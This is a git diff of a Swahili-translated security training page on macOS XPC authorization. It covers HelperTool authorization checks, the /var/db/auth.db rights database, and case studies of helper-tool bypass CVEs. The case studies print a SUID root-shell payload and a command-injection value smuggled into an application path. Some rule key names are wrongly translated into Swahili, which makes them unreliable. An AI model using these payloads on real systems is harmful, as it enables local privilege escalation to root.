@@ -1,32 +1,34 @@
-# XPC Authorization
+# <span class="translation-source-anchor" id="macos-xpc-authorization"></span>Uidhinishaji wa XPC wa macOS
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## XPC Authorization
+## <span class="translation-source-anchor" id="xpc-authorization"></span>Uidhinishaji wa XPC
 
-Apple pia hutoa njia nyingine ya kuthibitisha ikiwa process inayounganisha ina **ruhusa ya kuita exposed XPC method**.<sup>[[2]](#references)</sup>
+Apple pia hutoa njia nyingine ya kuthibitisha kama mchakato unaounganisha una **ruhusa ya kuita mbinu ya XPC iliyo wazi**.<sup>[[2]](#references)</sup>
 
-Wakati application inahitaji **kutekeleza vitendo kama mtumiaji mwenye privileged**, badala ya kuendesha app kama mtumiaji mwenye privileged, kwa kawaida husakinisha HelperTool kama root ikiwa XPC service inayoweza kuitwa kutoka kwenye app ili kutekeleza vitendo hivyo. Hata hivyo, app inayoita service inapaswa kuwa na authorization ya kutosha.
+Programu inapohitaji **kutekeleza vitendo kama mtumiaji mwenye mapendeleo ya juu**, badala ya kuiendesha programu kama mtumiaji mwenye mapendeleo ya juu, kwa kawaida husakinisha HelperTool kama huduma ya XPC inayoendeshwa kama root. Programu inaweza kuiita huduma hiyo ili itekeleze vitendo hivyo. Hata hivyo, programu inayoita huduma hiyo inapaswa kuwa na uidhinishaji wa kutosha.
 
-### ShouldAcceptNewConnection kila wakati YES
+### <span class="translation-source-anchor" id="shouldacceptnewconnection-always-yes"></span>ShouldAcceptNewConnection huwa inarudisha YES
 
-Mfano unaweza kupatikana kwenye [EvenBetterAuthorizationSample](https://github.com/brenwell/EvenBetterAuthorizationSample). Katika `App/AppDelegate.m` inajaribu **kuunganisha** kwenye **HelperTool**. Na katika `HelperTool/HelperTool.m`, function **`shouldAcceptNewConnection`** **haitakagua** mahitaji yoyote yaliyoonyeshwa hapo awali. Kila wakati itarudisha YES:<sup>[[1]](#references)</sup>
+Mfano unaweza kupatikana katika [EvenBetterAuthorizationSample](https://github.com/brenwell/EvenBetterAuthorizationSample). Katika `App/AppDelegate.m` inajaribu **kuunganisha** na **HelperTool**. Na katika `HelperTool/HelperTool.m`, chaguo la kukokotoa **`shouldAcceptNewConnection`** **halikagui** masharti yoyote kati ya yale yaliyoonyeshwa awali. Hurejesha YES kila wakati:<sup>[[1]](#references)</sup>
+
 ```objectivec
 - (BOOL)listener:(NSXPCListener *)listener shouldAcceptNewConnection:(NSXPCConnection *)newConnection
-// Called by our XPC listener when a new connection comes in.  We configure the connection
-// with our protocol and ourselves as the main object.
+    // Called by our XPC listener when a new connection comes in.  We configure the connection
+    // with our protocol and ourselves as the main object.
 {
-assert(listener == self.listener);
-#pragma unused(listener)
-assert(newConnection != nil);
+    assert(listener == self.listener);
+    #pragma unused(listener)
+    assert(newConnection != nil);
 
-newConnection.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(HelperToolProtocol)];
-newConnection.exportedObject = self;
-[newConnection resume];
+    newConnection.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(HelperToolProtocol)];
+    newConnection.exportedObject = self;
+    [newConnection resume];
 
-return YES;
+    return YES;
 }
 ```
+
 Kwa maelezo zaidi kuhusu jinsi ya kusanidi ukaguzi huu ipasavyo:
 
 
@@ -34,68 +36,73 @@ Kwa maelezo zaidi kuhusu jinsi ya kusanidi ukaguzi huu ipasavyo:
 macos-xpc-connecting-process-check/
 {{#endref}}
 
-### Haki za programu
+### <span class="translation-source-anchor" id="application-rights"></span>Haki za programu
 
-Hata hivyo, kuna **mchakato fulani wa authorization unaofanyika wakati method kutoka kwenye HelperTool inapoitwa**.
+Hata hivyo, **uidhinishaji fulani hufanyika mbinu ya HelperTool inapoitiwa**.
 
-Function **`applicationDidFinishLaunching`** kutoka `App/AppDelegate.m` itaunda authorization reference tupu baada ya app kuanza. Hii inapaswa kufanya kazi kila wakati.\
-Kisha, itajaribu **kuongeza baadhi ya rights** kwenye authorization reference hiyo kwa kuita `setupAuthorizationRights`:
+Chaguo la kukokotoa **`applicationDidFinishLaunching`** katika `App/AppDelegate.m` huunda rejeleo tupu la uidhinishaji baada ya programu kuanza. Hili linapaswa kufanikiwa kila wakati.\
+Kisha, hujaribu **kuongeza baadhi ya haki** kwenye rejeleo hilo la uidhinishaji kwa kuita `setupAuthorizationRights`:
+
 ```objectivec
 - (void)applicationDidFinishLaunching:(NSNotification *)note
 {
-[...]
-err = AuthorizationCreate(NULL, NULL, 0, &self->_authRef);
-if (err == errAuthorizationSuccess) {
-err = AuthorizationMakeExternalForm(self->_authRef, &extForm);
-}
-if (err == errAuthorizationSuccess) {
-self.authorization = [[NSData alloc] initWithBytes:&extForm length:sizeof(extForm)];
-}
-assert(err == errAuthorizationSuccess);
+    [...]
+    err = AuthorizationCreate(NULL, NULL, 0, &self->_authRef);
+    if (err == errAuthorizationSuccess) {
+        err = AuthorizationMakeExternalForm(self->_authRef, &extForm);
+    }
+    if (err == errAuthorizationSuccess) {
+        self.authorization = [[NSData alloc] initWithBytes:&extForm length:sizeof(extForm)];
+    }
+    assert(err == errAuthorizationSuccess);
 
-// If we successfully connected to Authorization Services, add definitions for our default
-// rights (unless they're already in the database).
+    // If we successfully connected to Authorization Services, add definitions for our default
+    // rights (unless they're already in the database).
 
-if (self->_authRef) {
-[Common setupAuthorizationRights:self->_authRef];
-}
+    if (self->_authRef) {
+        [Common setupAuthorizationRights:self->_authRef];
+    }
 
-[self.window makeKeyAndOrderFront:self];
+    [self.window makeKeyAndOrderFront:self];
 }
 ```
-Kazi `setupAuthorizationRights` kutoka `Common/Common.m` itahifadhi kwenye auth database `/var/db/auth.db` ruhusa za application. Zingatia kwamba itaongeza tu ruhusa ambazo bado hazipo kwenye database:
+
+Chaguo la kukokotoa `setupAuthorizationRights` katika `Common/Common.m` huhifadhi haki za programu kwenye hifadhidata ya uidhinishaji `/var/db/auth.db`. Kumbuka kwamba huongeza tu haki ambazo bado hazipo kwenye hifadhidata:
+
 ```objectivec
 + (void)setupAuthorizationRights:(AuthorizationRef)authRef
-// See comment in header.
+    // See comment in header.
 {
-assert(authRef != NULL);
-[Common enumerateRightsUsingBlock:^(NSString * authRightName, id authRightDefault, NSString * authRightDesc) {
-OSStatus    blockErr;
+    assert(authRef != NULL);
+    [Common enumerateRightsUsingBlock:^(NSString * authRightName, id authRightDefault, NSString * authRightDesc) {
+        OSStatus    blockErr;
 
-// First get the right.  If we get back errAuthorizationDenied that means there's
-// no current definition, so we add our default one.
+        // First get the right.  If we get back errAuthorizationDenied that means there's
+        // no current definition, so we add our default one.
 
-blockErr = AuthorizationRightGet([authRightName UTF8String], NULL);
-if (blockErr == errAuthorizationDenied) {
-blockErr = AuthorizationRightSet(
-authRef,                                    // authRef
-[authRightName UTF8String],                 // rightName
-(__bridge CFTypeRef) authRightDefault,      // rightDefinition
-(__bridge CFStringRef) authRightDesc,       // descriptionKey
-NULL,                                       // bundle (NULL implies main bundle)
-CFSTR("Common")                             // localeTableName
-);
-assert(blockErr == errAuthorizationSuccess);
-} else {
-// A right already exists (err == noErr) or any other error occurs, we
-// assume that it has been set up in advance by the system administrator or
-// this is the second time we've run.  Either way, there's nothing more for
-// us to do.
-}
-}];
+        blockErr = AuthorizationRightGet([authRightName UTF8String], NULL);
+        if (blockErr == errAuthorizationDenied) {
+            blockErr = AuthorizationRightSet(
+                authRef,                                    // authRef
+                [authRightName UTF8String],                 // rightName
+                (__bridge CFTypeRef) authRightDefault,      // rightDefinition
+                (__bridge CFStringRef) authRightDesc,       // descriptionKey
+                NULL,                                       // bundle (NULL implies main bundle)
+                CFSTR("Common")                             // localeTableName
+            );
+            assert(blockErr == errAuthorizationSuccess);
+        } else {
+            // A right already exists (err == noErr) or any other error occurs, we
+            // assume that it has been set up in advance by the system administrator or
+            // this is the second time we've run.  Either way, there's nothing more for
+            // us to do.
+        }
+    }];
 }
 ```
-Kazi `enumerateRightsUsingBlock` ndiyo inayotumiwa kupata permissions za applications, ambazo zimefafanuliwa katika `commandInfo`:
+
+Chaguo la kukokotoa `enumerateRightsUsingBlock` ndilo linalotumika kupata ruhusa za programu, ambazo zimefafanuliwa katika `commandInfo`:
+
 ```objectivec
 static NSString * kCommandKeyAuthRightName    = @"authRightName";
 static NSString * kCommandKeyAuthRightDefault = @"authRightDefault";
@@ -103,163 +110,171 @@ static NSString * kCommandKeyAuthRightDesc    = @"authRightDescription";
 
 + (NSDictionary *)commandInfo
 {
-static dispatch_once_t sOnceToken;
-static NSDictionary *  sCommandInfo;
+    static dispatch_once_t sOnceToken;
+    static NSDictionary *  sCommandInfo;
 
-dispatch_once(&sOnceToken, ^{
-sCommandInfo = @{
-NSStringFromSelector(@selector(readLicenseKeyAuthorization:withReply:)) : @{
-kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.readLicenseKey",
-kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
-kCommandKeyAuthRightDesc    : NSLocalizedString(
-@"EBAS is trying to read its license key.",
-@"prompt shown when user is required to authorize to read the license key"
-)
-},
-NSStringFromSelector(@selector(writeLicenseKey:authorization:withReply:)) : @{
-kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.writeLicenseKey",
-kCommandKeyAuthRightDefault : @kAuthorizationRuleAuthenticateAsAdmin,
-kCommandKeyAuthRightDesc    : NSLocalizedString(
-@"EBAS is trying to write its license key.",
-@"prompt shown when user is required to authorize to write the license key"
-)
-},
-NSStringFromSelector(@selector(bindToLowNumberPortAuthorization:withReply:)) : @{
-kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.startWebService",
-kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
-kCommandKeyAuthRightDesc    : NSLocalizedString(
-@"EBAS is trying to start its web service.",
-@"prompt shown when user is required to authorize to start the web service"
-)
-}
-};
-});
-return sCommandInfo;
+    dispatch_once(&sOnceToken, ^{
+        sCommandInfo = @{
+            NSStringFromSelector(@selector(readLicenseKeyAuthorization:withReply:)) : @{
+                kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.readLicenseKey",
+                kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
+                kCommandKeyAuthRightDesc    : NSLocalizedString(
+                    @"EBAS is trying to read its license key.",
+                    @"prompt shown when user is required to authorize to read the license key"
+                )
+            },
+            NSStringFromSelector(@selector(writeLicenseKey:authorization:withReply:)) : @{
+                kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.writeLicenseKey",
+                kCommandKeyAuthRightDefault : @kAuthorizationRuleAuthenticateAsAdmin,
+                kCommandKeyAuthRightDesc    : NSLocalizedString(
+                    @"EBAS is trying to write its license key.",
+                    @"prompt shown when user is required to authorize to write the license key"
+                )
+            },
+            NSStringFromSelector(@selector(bindToLowNumberPortAuthorization:withReply:)) : @{
+                kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.startWebService",
+                kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
+                kCommandKeyAuthRightDesc    : NSLocalizedString(
+                    @"EBAS is trying to start its web service.",
+                    @"prompt shown when user is required to authorize to start the web service"
+                )
+            }
+        };
+    });
+    return sCommandInfo;
 }
 
 + (NSString *)authorizationRightForCommand:(SEL)command
-// See comment in header.
+    // See comment in header.
 {
-return [self commandInfo][NSStringFromSelector(command)][kCommandKeyAuthRightName];
+    return [self commandInfo][NSStringFromSelector(command)][kCommandKeyAuthRightName];
 }
 
 + (void)enumerateRightsUsingBlock:(void (^)(NSString * authRightName, id authRightDefault, NSString * authRightDesc))block
-// Calls the supplied block with information about each known authorization right..
+    // Calls the supplied block with information about each known authorization right..
 {
-[self.commandInfo enumerateKeysAndObjectsUsingBlock:^(id key, id obj, BOOL *stop) {
-#pragma unused(key)
-#pragma unused(stop)
-NSDictionary *  commandDict;
-NSString *      authRightName;
-id              authRightDefault;
-NSString *      authRightDesc;
+    [self.commandInfo enumerateKeysAndObjectsUsingBlock:^(id key, id obj, BOOL *stop) {
+        #pragma unused(key)
+        #pragma unused(stop)
+        NSDictionary *  commandDict;
+        NSString *      authRightName;
+        id              authRightDefault;
+        NSString *      authRightDesc;
 
-// If any of the following asserts fire it's likely that you've got a bug
-// in sCommandInfo.
+        // If any of the following asserts fire it's likely that you've got a bug
+        // in sCommandInfo.
 
-commandDict = (NSDictionary *) obj;
-assert([commandDict isKindOfClass:[NSDictionary class]]);
+        commandDict = (NSDictionary *) obj;
+        assert([commandDict isKindOfClass:[NSDictionary class]]);
 
-authRightName = [commandDict objectForKey:kCommandKeyAuthRightName];
-assert([authRightName isKindOfClass:[NSString class]]);
+        authRightName = [commandDict objectForKey:kCommandKeyAuthRightName];
+        assert([authRightName isKindOfClass:[NSString class]]);
 
-authRightDefault = [commandDict objectForKey:kCommandKeyAuthRightDefault];
-assert(authRightDefault != nil);
+        authRightDefault = [commandDict objectForKey:kCommandKeyAuthRightDefault];
+        assert(authRightDefault != nil);
 
-authRightDesc = [commandDict objectForKey:kCommandKeyAuthRightDesc];
-assert([authRightDesc isKindOfClass:[NSString class]]);
+        authRightDesc = [commandDict objectForKey:kCommandKeyAuthRightDesc];
+        assert([authRightDesc isKindOfClass:[NSString class]]);
 
-block(authRightName, authRightDefault, authRightDesc);
-}];
+        block(authRightName, authRightDefault, authRightDesc);
+    }];
 }
 ```
-Hii inamaanisha kwamba mwishoni mwa mchakato huu, ruhusa zilizotangazwa ndani ya `commandInfo` zitahifadhiwa katika `/var/db/auth.db`. Kwa **kila method** ambayo **itahitaji authentication**, database itakuwa na **jina la permission** na **`kCommandKeyAuthRightDefault`**. Hiki cha mwisho **kinaonyesha nani anaweza kupata right hii**.<sup>[[1]](#references)</sup>
 
-Kuna scopes tofauti zinazoonyesha nani anaweza kufikia right fulani. Baadhi yake zimefafanuliwa katika [AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h) (unaweza kupata [zote hapa](https://www.dssw.co.uk/reference/authorization-rights/)), lakini kwa muhtasari:<sup>[[9]](#references)[[10]](#references)</sup>
+Hii inamaanisha kwamba mwishoni mwa mchakato huu, ruhusa zilizotangazwa ndani ya `commandInfo` zitahifadhiwa katika `/var/db/auth.db`. Kwa **kila mbinu** itakayohitaji **uthibitishaji**, hifadhidata huwa na **jina la ruhusa** na **`kCommandKeyAuthRightDefault`**. Hii ya mwisho **huonyesha ni nani anayeweza kupata haki hii**.<sup>[[1]](#references)</sup>
 
-<table><thead><tr><th width="284.3333333333333">Jina</th><th width="165">Thamani</th><th>Maelezo</th></tr></thead><tbody><tr><td>kAuthorizationRuleClassAllow</td><td>allow</td><td>Mtu yeyote</td></tr><tr><td>kAuthorizationRuleClassDeny</td><td>deny</td><td>Hakuna mtu</td></tr><tr><td>kAuthorizationRuleIsAdmin</td><td>is-admin</td><td>Mtumiaji wa sasa anahitaji kuwa admin (ndani ya admin group)</td></tr><tr><td>kAuthorizationRuleAuthenticateAsSessionUser</td><td>authenticate-session-owner</td><td>Muulize mtumiaji afanye authentication.</td></tr><tr><td>kAuthorizationRuleAuthenticateAsAdmin</td><td>authenticate-admin</td><td>Muulize mtumiaji afanye authentication. Anahitaji kuwa admin (ndani ya admin group)</td></tr><tr><td>kAuthorizationRightRule</td><td>rule</td><td>Specify rules</td></tr><tr><td>kAuthorizationComment</td><td>comment</td><td>Specify some extra comments on the right</td></tr></tbody></table>
+Kuna viwango tofauti vinavyoonyesha ni nani anayeweza kufikia haki fulani. Baadhi yake yamefafanuliwa katika [AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h) (unaweza kupata [yote hapa](https://www.dssw.co.uk/reference/authorization-rights/)), lakini kwa muhtasari:<sup>[[9]](#references)[[10]](#references)</sup>
 
-### Uthibitishaji wa Rights
+<table><thead><tr><th width="284.3333333333333">Name</th><th width="165">Value</th><th>Description</th></tr></thead><tbody><tr><td><code>kAuthorizationRuleClassAllow</code></td><td><code>allow</code></td><td>Anyone</td></tr><tr><td><code>kAuthorizationRuleClassDeny</code></td><td><code>deny</code></td><td>Nobody</td></tr><tr><td><code>kAuthorizationRuleIsAdmin</code></td><td><code>is-admin</code></td><td>Current user needs to be an admin (inside admin group)</td></tr><tr><td><code>kAuthorizationRuleAuthenticateAsSessionUser</code></td><td><code>authenticate-session-owner</code></td><td>Ask user to authenticate.</td></tr><tr><td><code>kAuthorizationRuleAuthenticateAsAdmin</code></td><td><code>authenticate-admin</code></td><td>Ask user to authenticate. He needs to be an admin (inside admin group)</td></tr><tr><td><code>kAuthorizationRightRule</code></td><td><code>rule</code></td><td>Specify rules</td></tr><tr><td><code>kAuthorizationComment</code></td><td><code>comment</code></td><td>Specify some extra comments on the right</td></tr></tbody></table>
 
-Katika `HelperTool/HelperTool.m`, function **`readLicenseKeyAuthorization`** hukagua ikiwa caller ameidhinishwa **kutekeleza method hiyo** kwa kuita function **`checkAuthorization`**. Function hii hukagua ikiwa **authData** iliyotumwa na process inayoita ina **format sahihi**, kisha hukagua **kinachohitajika ili kupata right** ya kuita method hiyo mahususi. Ikiwa kila kitu kitaenda vizuri, **`error` itakayerudishwa itakuwa `nil`**:
+### <span class="translation-source-anchor" id="rights-verification"></span>Uthibitishaji wa Haki
+
+Katika `HelperTool/HelperTool.m`, chaguo la kukokotoa **`readLicenseKeyAuthorization`** hukagua kama mpigaji anaidhinishwa **kutekeleza mbinu hiyo** kwa kuita chaguo la kukokotoa **`checkAuthorization`**. Chaguo hili la kukokotoa hukagua kama **authData** iliyotumwa na mchakato unaopiga simu ina **muundo sahihi** , kisha hukagua **kinachohitajika ili kupata haki** ya kuita mbinu husika. Ikienda vizuri, **hitilafu iliyorejeshwa `error` itakuwa `nil`**:
+
 ```objectivec
 - (NSError *)checkAuthorization:(NSData *)authData command:(SEL)command
 {
-[...]
+    [...]
 
-// First check that authData looks reasonable.
+    // First check that authData looks reasonable.
 
-error = nil;
-if ( (authData == nil) || ([authData length] != sizeof(AuthorizationExternalForm)) ) {
-error = [NSError errorWithDomain:NSOSStatusErrorDomain code:paramErr userInfo:nil];
-}
+    error = nil;
+    if ( (authData == nil) || ([authData length] != sizeof(AuthorizationExternalForm)) ) {
+        error = [NSError errorWithDomain:NSOSStatusErrorDomain code:paramErr userInfo:nil];
+    }
 
-// Create an authorization ref from that the external form data contained within.
+    // Create an authorization ref from that the external form data contained within.
 
-if (error == nil) {
-err = AuthorizationCreateFromExternalForm([authData bytes], &authRef);
+    if (error == nil) {
+        err = AuthorizationCreateFromExternalForm([authData bytes], &authRef);
 
-// Authorize the right associated with the command.
+        // Authorize the right associated with the command.
 
-if (err == errAuthorizationSuccess) {
-AuthorizationItem   oneRight = { NULL, 0, NULL, 0 };
-AuthorizationRights rights   = { 1, &oneRight };
+        if (err == errAuthorizationSuccess) {
+            AuthorizationItem   oneRight = { NULL, 0, NULL, 0 };
+            AuthorizationRights rights   = { 1, &oneRight };
 
-oneRight.name = [[Common authorizationRightForCommand:command] UTF8String];
-assert(oneRight.name != NULL);
+            oneRight.name = [[Common authorizationRightForCommand:command] UTF8String];
+            assert(oneRight.name != NULL);
 
-err = AuthorizationCopyRights(
-authRef,
-&rights,
-NULL,
-kAuthorizationFlagExtendRights | kAuthorizationFlagInteractionAllowed,
-NULL
-);
-}
-if (err != errAuthorizationSuccess) {
-error = [NSError errorWithDomain:NSOSStatusErrorDomain code:err userInfo:nil];
-}
-}
+            err = AuthorizationCopyRights(
+                authRef,
+                &rights,
+                NULL,
+                kAuthorizationFlagExtendRights | kAuthorizationFlagInteractionAllowed,
+                NULL
+            );
+        }
+        if (err != errAuthorizationSuccess) {
+            error = [NSError errorWithDomain:NSOSStatusErrorDomain code:err userInfo:nil];
+        }
+    }
 
-if (authRef != NULL) {
-junk = AuthorizationFree(authRef, 0);
-assert(junk == errAuthorizationSuccess);
-}
+    if (authRef != NULL) {
+        junk = AuthorizationFree(authRef, 0);
+        assert(junk == errAuthorizationSuccess);
+    }
 
-return error;
+    return error;
 }
 ```
-Ili **kuangalia masharti ya kupata haki** ya kuita method hiyo, `authorizationRightForCommand` hukagua object ya **`commandInfo`** iliyotajwa awali. Kisha huita **`AuthorizationCopyRights`** ili kuangalia **ikiwa caller ana haki** za kuinvoke function hiyo (kumbuka kuwa flags zinaruhusu mwingiliano na user).<sup>[[1]](#references)[[3]](#references)</sup>
 
-Katika hali hii, ili kuita function `readLicenseKeyAuthorization`, `kCommandKeyAuthRightDefault` imefafanuliwa kuwa `@kAuthorizationRuleClassAllow`. Kwa hiyo, **mtu yeyote anaweza kuiita**.
+Ili **kuangalia masharti ya kupata haki** ya kuita njia hiyo, `authorizationRightForCommand` hukagua kitu cha **`commandInfo`** kilichotajwa awali. Kisha huita **`AuthorizationCopyRights`** ili kuangalia **ikiwa mpigaji ana haki** za kuita chaguo hilo (kumbuka kwamba alama huruhusu mwingiliano na mtumiaji).<sup>[[1]](#references)[[3]](#references)</sup>
 
-### Maelezo ya DB
+Katika hali hii, ili kuita chaguo la kukokotoa `readLicenseKeyAuthorization`, `kCommandKeyAuthRightDefault` imefafanuliwa kuwa `@kAuthorizationRuleClassAllow`. Kwa hivyo, **mtu yeyote anaweza kuliita**.
 
-Ilitajwa kuwa taarifa hii imehifadhiwa katika `/var/db/auth.db`. Unaweza kuorodhesha rules zote zilizohifadhiwa kwa:
+### <span class="translation-source-anchor" id="db-information"></span>Taarifa za DB
+
+Ilitajwa kwamba taarifa hii huhifadhiwa katika `/var/db/auth.db`. Unaweza kuorodhesha sheria zote zilizohifadhiwa kwa kutumia:
+
 ```sql
 sudo sqlite3 /var/db/auth.db
 SELECT name FROM rules;
 SELECT name FROM rules WHERE name LIKE '%safari%';
 ```
+
 Kisha, unaweza kusoma ni nani anayeweza kufikia haki hiyo kwa kutumia:
+
 ```bash
 security authorizationdb read com.apple.safaridriver.allow
 ```
-### Haki zinazoruhusu
 
-Unaweza kupata **mipangilio yote ya permissions** [**hapa**](https://www.dssw.co.uk/reference/authorization-rights/), lakini mchanganyiko ambao hautahitaji mwingiliano wa user utakuwa:<sup>[[10]](#references)</sup>
+### <span class="translation-source-anchor" id="permissive-rights"></span>Haki zinazoruhusu kwa upana
 
-1. **'authenticate-user': 'false'**
-- Hii ndiyo key ya moja kwa moja zaidi. Ikiwekwa kuwa `false`, inabainisha kwamba user hahitaji kutoa authentication ili kupata haki hii.
-- Hii hutumika **pamoja na mojawapo ya 2 zilizo hapa chini au kuonyesha group** ambayo user lazima awe mwanachama wake.
-2. **'allow-root': 'true'**
-- Ikiwa user anaendesha kama root user (ambaye ana permissions zilizoinuliwa), na key hii imewekwa kuwa `true`, root user anaweza kupata haki hii bila authentication zaidi. Hata hivyo, kwa kawaida, kufikia hali ya root user tayari huhitaji authentication, hivyo hii si hali ya "no authentication" kwa users wengi.
-3. **'session-owner': 'true'**
-- Ikiwekwa kuwa `true`, owner wa session (user aliyeingia kwa sasa) atapata haki hii automatically. Hii inaweza kupita authentication ya ziada ikiwa user tayari ameingia.
+Unaweza kupata **usanidi wote wa ruhusa** [**hapa**](https://www.dssw.co.uk/reference/authorization-rights/), lakini michanganyiko ambayo haitahitaji mwingiliano wa mtumiaji ni:<sup>[[10]](#references)</sup>
+
+1. **'thibitisha-mtumiaji': 'siyo'**
+   - Huu ndio ufunguo wa moja kwa moja zaidi. Ukiwekwa kuwa `false`, hubainisha kwamba mtumiaji hahitaji kuthibitisha utambulisho wake ili kupata haki hii.
+   - Hutumika **pamoja na mojawapo ya vipengele viwili vilivyo hapa chini, au kuonyesha kundi ambalo** mtumiaji lazima awe mwanachama wake.
+2. **'allow-root': 'kweli'**
+   - Ikiwa mtumiaji anatumia akaunti ya mtumiaji root (yenye ruhusa za juu), na ufunguo huu umewekwa kuwa `true`, mtumiaji root anaweza kupata haki hii bila uthibitishaji mwingine. Hata hivyo, kwa kawaida, kupata hadhi ya mtumiaji root tayari huhitaji uthibitishaji, kwa hivyo kwa watumiaji wengi hili si tukio la "kutohitaji uthibitishaji".
+3. **'mmiliki-wa-kipindi': 'kweli'**
+   - Ukiwekwa kuwa `true`, mmiliki wa kipindi (mtumiaji aliyeingia kwa sasa) atapata haki hii moja kwa moja. Hili linaweza kupita uthibitishaji wa ziada ikiwa mtumiaji tayari ameingia.
 4. **'shared': 'true'**
-- Key hii haitoi haki bila authentication. Badala yake, ikiwekwa kuwa `true`, inamaanisha kwamba baada ya haki hiyo kuthibitishwa, inaweza kushirikiwa kati ya processes nyingi bila kila process kuhitaji kufanya authentication tena. Hata hivyo, utoaji wa kwanza wa haki hiyo bado utahitaji authentication isipokuwa ikiwa imeunganishwa na keys nyingine kama `'authenticate-user': 'false'`.
+   - Ufunguo huu hautoi haki bila uthibitishaji. Badala yake, ukiwekwa kuwa `true`, humaanisha kwamba baada ya haki kuthibitishwa, inaweza kushirikiwa na michakato mingi bila kila mmoja kuhitaji kuthibitisha tena. Lakini utoaji wa awali wa haki hiyo bado utahitaji uthibitishaji, isipokuwa ukiunganishwa na funguo nyingine kama vile `'authenticate-user': 'false'`.
 
-Unaweza [**kutumia script hii**](https://gist.github.com/carlospolop/96ecb9e385a4667b9e40b24e878652f9) kupata rights zinazovutia:
+Unaweza [**kutumia hati hii**](https://gist.github.com/carlospolop/96ecb9e385a4667b9e40b24e878652f9) kupata haki zinazovutia:
+
 ```bash
 Rights with 'authenticate-user': 'false':
 is-admin (admin), is-admin-nonshared (admin), is-appstore (_appstore), is-developer (_developer), is-lpadmin (_lpadmin), is-root (run as root), is-session-owner (session owner), is-webdeveloper (_webdeveloper), system-identity-write-self (session owner), system-install-iap-software (run as root), system-install-software-iap (run as root)
@@ -270,48 +285,54 @@ com-apple-aosnotification-findmymac-remove, com-apple-diskmanagement-reservekek,
 Rights with 'session-owner': 'true':
 authenticate-session-owner, authenticate-session-owner-or-admin, authenticate-session-user, com-apple-safari-allow-apple-events-to-run-javascript, com-apple-safari-allow-javascript-in-smart-search-field, com-apple-safari-allow-unsigned-app-extensions, com-apple-safari-install-ephemeral-extensions, com-apple-safari-show-credit-card-numbers, com-apple-safari-show-passwords, com-apple-icloud-passwordreset, com-apple-icloud-passwordreset, is-session-owner, system-identity-write-self, use-login-window-ui
 ```
-### Uchunguzi wa Kesi za Authorization Bypass
 
-- **CVE-2025-65842 – Acustica Audio Aquarius HelperTool**: Huduma ya upendeleo ya Mach `com.acustica.HelperTool` inakubali kila connection, na routine yake ya `checkAuthorization:` huita `AuthorizationCopyRights(NULL, …)`, hivyo blob yoyote ya baiti 32 hupita. Kisha `executeCommand:authorization:withReply:` huingiza strings zinazodhibitiwa na attacker na kutenganishwa kwa koma kwenye `NSTask` kama root, na kufanya payload kama vile:
+### <span class="translation-source-anchor" id="authorization-bypass-case-studies"></span>Uchunguzi wa Matukio ya Kukwepa Uidhinishaji
+
+- **CVE-2025-65842 – Acustica Audio Aquarius HelperTool**: Huduma ya Mach yenye ruhusa za juu `com.acustica.HelperTool` hukubali kila muunganisho, na utaratibu wake wa `checkAuthorization:` huita `AuthorizationCopyRights(NULL, …)`, kwa hivyo blob yoyote yenye baiti 32 hupita. Kisha `executeCommand:authorization:withReply:` hupitisha mifuatano iliyotenganishwa kwa koma na kudhibitiwa na mshambuliaji kwa `NSTask` kama mtumiaji root, na hivyo kuruhusu mizigo kama vile:
+
 ```bash
 "/bin/sh,-c,cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash"
 ```
-unda trivially kuunda shell ya SUID root. Maelezo yako kwenye [write-up hii](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/).<sup>[[6]](#references)</sup>
-- **CVE-2025-55076 – Plugin Alliance InstallationHelper**: Listener hurudisha YES kila wakati, na pattern ileile ya NULL `AuthorizationCopyRights` inaonekana kwenye `checkAuthorization:`. Method `exchangeAppWithReply:` huunganisha input ya mshambuliaji kwenye string ya `system()` mara mbili, hivyo kuingiza shell metacharacters kwenye `appPath` (kwa mfano `"/Applications/Test.app";chmod 4755 /tmp/rootbash;`) husababisha root code execution kupitia Mach service `com.plugin-alliance.pa-installationhelper`. Maelezo zaidi [hapa](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/).<sup>[[7]](#references)</sup>
-- **CVE-2024-4395 – Jamf Compliance Editor helper**: Kuendesha audit huunda `/Library/LaunchDaemons/com.jamf.complianceeditor.helper.plist`, hufichua Mach service `com.jamf.complianceeditor.helper`, na ku-export `-executeScriptAt:arguments:then:` bila kuthibitisha `AuthorizationExternalForm` au code signature ya caller. Exploit rahisi huunda reference tupu kwa `AuthorizationCreate`, huunganisha kwa `[[NSXPCConnection alloc] initWithMachServiceName:options:NSXPCConnectionPrivileged]`, na kuita method hiyo ili kutekeleza binaries arbitrary kama root. Maelezo kamili ya reversing (pamoja na PoC) yako kwenye [write-up ya Mykola Grymalyuk](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html).<sup>[[4]](#references)</sup>
-- **CVE-2025-25251 – FortiClient Mac helper**: FortiClient Mac 7.0.0–7.0.14, 7.2.0–7.2.8 na 7.4.0–7.4.2 zilikubali ujumbe wa XPC uliotengenezwa maalum ambao ulifikia helper yenye privileges bila authorization gates. Kwa kuwa helper iliitegemea `AuthorizationRef` yake yenye privileges, user yeyote wa ndani aliyeweza kutuma ujumbe kwa service angeweza kuilazimisha kutekeleza mabadiliko ya configuration au commands arbitrary kama root. Maelezo yako kwenye [muhtasari wa ushauri wa SentinelOne](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/).<sup>[[5]](#references)</sup>
 
-#### Vidokezo vya rapid triage
